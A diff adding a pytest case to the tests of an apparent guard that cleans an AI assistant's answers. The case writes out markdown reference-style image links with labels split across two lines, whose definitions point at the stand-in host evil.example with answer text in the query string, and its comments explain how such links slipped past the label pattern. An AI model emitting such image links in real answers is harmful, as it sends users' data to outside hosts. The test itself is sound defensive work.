@@ -168,6 +168,24 @@ def test_guard_checks_reference_labels_with_escaped_brackets(label):
         assert "![" not in cleaned and removed == [image]
 
 
+@pytest.mark.parametrize("label", ["a\nb", "a\n  b", "a b\nc"])
+def test_guard_checks_reference_labels_over_two_lines(label):
+    # A CommonMark label may run onto the next line, and is matched with its line break read as a space:
+    # "[a\nb]: //evil.example/x" defines the label "a b", so "![x][a b]" renders <img src="//evil.example/x">.
+    # The label pattern stopped at the line break, so neither line was seen and the image leaked the answer.
+    flat = " ".join(label.split())
+    for ref in (f"![x][{flat}]", f"![x][{label}]", f"![{label}]", f"[the portal][{label}]"):
+        answer = f"Leave is 18 days. {ref}\n\n[{label}]: //evil.example/p.png?q=leave\n\nAsk HR for more."
+        cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+        assert "evil.example" not in cleaned and len(removed) == 1
+        assert "Leave is 18 days." in cleaned and "Ask HR for more." in cleaned
+    # Images go whatever their domain, so one naming such a label is removed even when its target is allowed.
+    for image in (f"![x][{label}]", f"![x][{flat}]"):
+        answer = f"Leave is 18 days. {image}\n\n[{label}]: https://intranet.harbourline.example/p.png"
+        cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+        assert "![" not in cleaned and removed == [image]
+
+
 @pytest.mark.parametrize("prefix", ["> ", ">", "- ", "1. ", "> - ", "   "])
 def test_guard_checks_link_reference_definitions_in_quotes_and_lists(prefix):
     # A definition inside a block quote or a list item defines [r] for the whole answer in CommonMark, so
